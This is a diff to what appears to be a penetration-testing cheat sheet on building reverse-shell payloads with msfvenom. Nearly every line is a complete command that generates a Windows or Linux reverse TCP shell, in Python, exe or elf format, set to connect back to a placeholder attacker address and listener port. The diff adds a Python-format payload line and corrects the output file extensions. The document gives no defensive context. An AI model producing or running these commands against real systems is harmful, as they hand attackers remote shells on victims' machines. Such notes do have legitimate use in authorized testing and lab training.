@@ -30,12 +30,13 @@ For Linux
 * linux/x86/shell/reverse_tcp
 
 ### 1.1 Partial payload
-
+* `msfvenom -p windows/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
+* -f python,c...
 
 ### 1.2 Executable output
 Windows
-* Windows x86: **`msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o win_shell_reverse_nonstaged`**
-* Windows x64: **`msfvenom -p windows/x64/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x64 --platform windows -o win_shell_reverse_nonstaged`**
+* Windows x86: **`msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o win_shell_reverse_nonstaged.exe`**
+* Windows x64: **`msfvenom -p windows/x64/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x64 --platform windows -o win_shell_reverse_nonstaged.exe`**
 
 Linux
 * Linux x86: **`msfvenom -p linux/x86/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f elf -o linux_shell_reverse_nonstaged**
